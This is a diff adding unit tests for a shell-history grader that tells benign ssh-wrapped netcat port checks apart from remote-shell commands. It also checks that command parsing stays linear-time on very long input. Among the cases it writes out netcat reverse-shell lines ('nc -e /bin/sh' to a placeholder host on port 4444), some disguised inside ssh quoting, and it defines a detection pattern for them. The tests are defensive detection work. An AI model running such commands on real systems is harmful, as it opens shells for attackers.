@@ -397,3 +397,46 @@ it("reads a long quoted body", () => {
   expect(shellHistoryGrade(`nc -z h 22; ${body}`).severity).toBeDefined();
   expect(performance.now() - started).toBeLessThan(5000);
 });
+
+// The quoted command given to ssh ends as a `sh -c` script does (#4289).
+describe("a port check over ssh", () => {
+  it.each([
+    `ssh web01 "nc -z db01 5432" && echo -e "ok"`,
+    `ssh web01 'nc -z db01 5432' && echo -e "ok"`,
+    `ssh -o StrictHostKeyChecking=no -p 22 ops@web01 "nc -z db01 5432"; echo -e ok`,
+    `ssh -t ops@web01 "nc -zv db01 22" || echo -e down`,
+    `ssh.exe web01 "nc -z db01 5432" 2>&1 | grep -e ok`,
+    `ssh web01 "sh -c 'nc -z db01 5432' && echo -e 'ok'"`,
+    `ssh web01 "sh -c 'nc -z db01 5432'; echo -e 'done'"`,
+    `sh -c "ssh web01 'nc -z db01 5432' && echo -e 'ok'"`,
+  ])("is not a remote shell: %s", (command) => {
+    expect(shellHistoryGrade(command).severity).not.toBe("High");
+    expect(judgePayload(command).reverseShell).toBe(false);
+  });
+
+  it.each([
+    `ssh web01 "nc -e /bin/sh ${P} 4444"`,
+    `ssh web01 "nc ${P} 4444 -e /bin/sh" && echo -e "ok"`,
+    `ssh -p 22 ops@web01 'nc ${P} 4444 -e /bin/sh'; echo done`,
+    `ssh web01 "nc" ${P} 4444 -e /bin/sh`,
+    `ssh web01 'nc ${P} 4444' -e /bin/sh`,
+    `ssh -o "ProxyCommand=x" web01 "nc ${P} 4444 -e /bin/sh"`,
+    `su -c "nc -z db01 5432" app && echo -e "ok"`,
+  ])("stays High: %s", (command) => {
+    expect(shellHistoryGrade(command).severity).toBe("High");
+  });
+
+  it.each([
+    ["spaces", `ssh ${" ".repeat(200_000)}`],
+    ["repeated options", `ssh ${"-o a ".repeat(40_000)}`],
+    ["repeated names", "ssh a ".repeat(33_000)],
+    ["repeated open quotes", 'ssh a "'.repeat(28_000)],
+    ["a long host", `ssh ${"a".repeat(200_000)}`],
+  ])("reads a long line with %s in linear time", (_name, line) => {
+    const start = performance.now();
+    // Only the reading of the command: the shell history grade of repeated `ssh a` is slow on its own.
+    const rule = new OneCommandRegExp(String.raw`\bnc\b`, /\s-e\b/, "-e");
+    rule.test(`nc -z db01 1 ${line}`);
+    expect(performance.now() - start).toBeLessThan(5000);
+  });
+});
